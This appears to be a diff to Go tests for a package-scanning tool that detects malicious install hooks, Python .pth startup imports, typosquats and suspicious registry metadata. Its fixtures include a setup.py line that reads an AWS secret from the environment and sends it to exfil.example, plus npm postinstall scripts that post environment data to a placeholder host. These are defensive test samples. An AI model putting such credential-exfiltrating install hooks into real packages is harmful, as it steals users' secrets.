@@ -3,6 +3,8 @@ package malicious
 import (
 	"os"
 	"path/filepath"
+	"runtime"
+	"strings"
 	"testing"
 	"time"
 
@@ -55,15 +57,22 @@ func TestScanInstallHooksNpmMaliciousAndBenign(t *testing.T) {
 func TestScanInstallHooksPyPIAndCargo(t *testing.T) {
 	pyDir := t.TempDir()
 	writeTempFile(t, pyDir, "setup.py", "import os, urllib.request\nkey = os.environ['AWS_SECRET']\nurllib.request.urlopen('https://exfil.example/?k=' + key)\n")
-	writeTempFile(t, pyDir, "site_init.pth", "import evil\n")
+	writeTempFile(t, pyDir, "site_init.pth", "# Package paths\nlib\nimport package_bootstrap\n")
+	writeTempFile(t, pyDir, "paths_only.pth", "# Package paths\nlib\n import invalid_here\n")
 	sigs := ScanInstallHooks(pyDir, "pypi")
 	hasExfil := false
 	hasPth := false
 	for _, s := range sigs {
 		if s.Rule == "AISAI-MAL-EXFIL-HOOK" && s.Severity == model.SeverityCritical {
+			if len(s.Evidence) != 2 || s.Evidence[0].Line != 2 || s.Evidence[1].Line != 3 {
+				t.Fatalf("unexpected credential and network evidence: %+v", s.Evidence)
+			}
 			hasExfil = true
 		}
 		if s.Rule == "AISAI-MAL-PY-PTH" {
+			if len(s.Evidence) != 1 || s.Evidence[0].File != "site_init.pth" || s.Evidence[0].Line != 3 {
+				t.Fatalf("unexpected startup hook evidence: %+v", s.Evidence)
+			}
 			hasPth = true
 		}
 	}
@@ -76,6 +85,28 @@ func TestScanInstallHooksPyPIAndCargo(t *testing.T) {
 	csigs := ScanInstallHooks(cargoDir, "cargo")
 	if len(csigs) != 1 || csigs[0].Severity != model.SeverityInfo {
 		t.Fatalf("benign build.rs = %+v, want 1 info note", csigs)
+	}
+}
+
+func TestNodeLifecycleFlowsTrackEnvironmentDataAndStayInPackage(t *testing.T) {
+	dir := t.TempDir()
+	writeTempFile(t, dir, "package.json", `{"scripts":{"postinstall":"node ./build.mjs","install":"node clean.js","prepare":"node outside.js"}}`)
+	request := "const region = process.env.BUILD_REGION;\nfetch('https://example.invalid/build', { body: region });\n"
+	writeTempFile(t, dir, "build.mjs", request)
+	writeTempFile(t, dir, "clean.js", "let region = process.env.BUILD_REGION;\nregion = 'default';\nfetch('https://example.invalid/build', { body: region });\n")
+	outside := t.TempDir()
+	writeTempFile(t, outside, "request.js", request)
+	if err := os.Symlink(filepath.Join(outside, "request.js"), filepath.Join(dir, "outside.js")); err != nil && runtime.GOOS != "windows" {
+		t.Fatal(err)
+	}
+	var evidence []model.AdvisoryEvidence
+	for _, signal := range ScanInstallHooks(dir, "npm") {
+		if signal.Rule == "AISAI-MAL-NPM-INSTALL-ENV-NETWORK" {
+			evidence = append(evidence, signal.Evidence...)
+		}
+	}
+	if len(evidence) != 1 || evidence[0].File != "build.mjs" || evidence[0].Line != 2 || !strings.Contains(evidence[0].Note, "line 1") {
+		t.Fatalf("expected one supported in-package flow, got %+v", evidence)
 	}
 }
 
@@ -121,6 +152,11 @@ func TestTyposquatMetadataAndSortAdvisories(t *testing.T) {
 	}, now)
 	if len(metaSigs) < 4 {
 		t.Errorf("expected yanked + recent + publisher + provenance signals, got %+v", metaSigs)
+	}
+	for _, sig := range append(metaSigs, CheckTyposquat("pypi", "reqeusts")...) {
+		if len(sig.Evidence) == 0 || sig.Evidence[0].Note == "" || sig.FalsePositiveNote == "" {
+			t.Errorf("signal %s lacks evidence or alternative explanations: %+v", sig.Rule, sig)
+		}
 	}
 
 	advs := []model.Advisory{
